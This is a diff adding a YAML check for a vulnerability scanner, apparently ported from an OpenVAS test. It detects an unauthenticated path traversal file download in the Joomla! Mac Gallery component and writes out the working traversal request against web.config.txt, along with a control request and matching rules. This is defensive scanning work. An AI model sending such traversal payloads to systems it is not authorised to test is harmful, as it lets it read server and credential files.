@@ -1,0 +1,120 @@
+# Joomla! Mac Gallery component albumid arbitrary file download (no CVE)
+#
+# The com_macgallery component's download view builds the file it sends from the
+# "albumid" request parameter without filtering it, so ../ sequences reach files
+# outside the component; the web.config.txt shipped in the Joomla! root is a
+# convenient benign proof.
+#
+# Detection (benign, read-only), under the web root, /joomla and /cms:
+#   GET <dir>/index.php?option=com_macgallery&view=download&albumid=../../web.config.txt
+#   must answer with "<configuration>" and "Joomla! Rule" (IIS rewrite rules of
+#   the Joomla! web.config.txt). QoD 75.
+#
+# Improvements over the reference check (2014/gb_joomla_mac_gallery_arbit_file_down_vuln.nasl):
+#   - A control request (an absent random file name through the same vector) must
+#     not return the same markers, so a responder that serves them on every
+#     request is not reported (fail-closed).
+#   - The file content is never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2014/gb_joomla_mac_gallery_arbit_file_down_vuln.nasl (GPL-2.0-only).
+uid: b6c33152-9095-4746-a2f8-05adf547c4e5
+name: "Joomla! Mac Gallery component arbitrary file download"
+description: |
+  Tests Joomla! sites running the Mac Gallery component (com_macgallery) for the
+  unauthenticated arbitrary file download in the albumid parameter of the
+  download view. Under the web root, /joomla and /cms the feed requests the
+  download view with albumid set to ../../web.config.txt and reports the site when
+  the reply carries "<configuration>" and "Joomla! Rule", the content of the
+  rewrite-rule file shipped in the Joomla! root. A control request with an absent
+  random file name through the same vector must not return it, so a server
+  that answers every request the same way is not reported. The content of the file is not copied into the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [joomla, mac-gallery, com_macgallery, file-download, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  # ── Loop group: every following step runs once per directory. ──────────
+  - id: init-log
+    action: set_var
+    var_name: log_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: t
+      over:
+        - {d: ""}
+        - {d: "/joomla"}
+        - {d: "/cms"}
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  - id: read-log
+    action: http_request
+    method: GET
+    path: "{{t.d}}/index.php?option=com_macgallery&view=download&albumid=../../web.config.txt"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: log_r
+
+  - id: log-content
+    action: match
+    source: log_r.body
+    pattern: "(?s)<configuration>.*Joomla! Rule"
+    condition: 'log_r.status == 200'
+    on_match:
+      set_vars:
+        hit: true
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{t.d}}/index.php?option=com_macgallery&view=download&albumid=../../noctis-absent-{{oob_token}}.txt"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'hit'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?s)<configuration>.*Joomla! Rule"
+    condition: 'hit && ctrl_r.status != 0'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  - id: report
+    action: match
+    source: log_r.body
+    pattern: "(?s)<configuration>.*Joomla! Rule"
+    condition: 'hit && ctrl_r.status != 0 && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "Joomla! Mac Gallery component arbitrary file download"
+        description: "An unauthenticated request to the download view of the Mac Gallery component with albumid set to ../../web.config.txt returned the Joomla! web.config.txt rewrite rules, while the same request for an absent file did not. The same flaw downloads any other file the web server user can read."
+        remediation: "Remove the Mac Gallery component or update it to a release that restricts the file the download view serves to the album files, and review what else under the web root is readable."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{t.d}}/index.php download view with albumid set to ../../web.config.txt returned the Joomla! rewrite rules; the control request for an absent file returned none (content not copied)"
+      stop: true
